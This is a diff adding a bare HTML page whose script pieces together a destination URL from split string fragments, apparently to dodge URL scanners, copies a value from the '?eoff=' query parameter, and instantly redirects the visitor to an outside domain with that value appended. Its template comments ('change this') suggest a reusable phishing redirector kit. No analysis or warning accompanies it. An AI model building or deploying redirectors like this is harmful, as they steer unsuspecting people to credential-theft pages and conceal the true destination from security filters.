@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <script>
+    (function () {
+      // Optional: grab fragment from query (?eoff=...)
+      const currentSearch = window.location.search;
+      const eoffIndex = currentSearch.indexOf('eoff=');
+      let fragmentPart = '';
+
+      if (eoffIndex !== -1) {
+        fragmentPart = currentSearch.substring(eoffIndex + 5);
+      }
+
+      // URL broken into parts
+      const p1 = 'ht';
+      const p2 = 'tps';
+      const p3 = '://';
+      const p4 = 'reconnect564';   // change this
+      const p5 = '.clarify';      // change this
+      const p6 = '.in.net';     // change this
+      const p7 = '/peahen974';          // optional extra
+
+      const finalUrl = p1 + p2 + p3 + p4 + p5 + p6 + p7;
+
+      // Instant redirect
+      window.location.replace(
+        finalUrl + (fragmentPart ? '#' + fragmentPart : '')
+      );
+    })();
+  </script>
+</head>
+<body></body>
+</html>
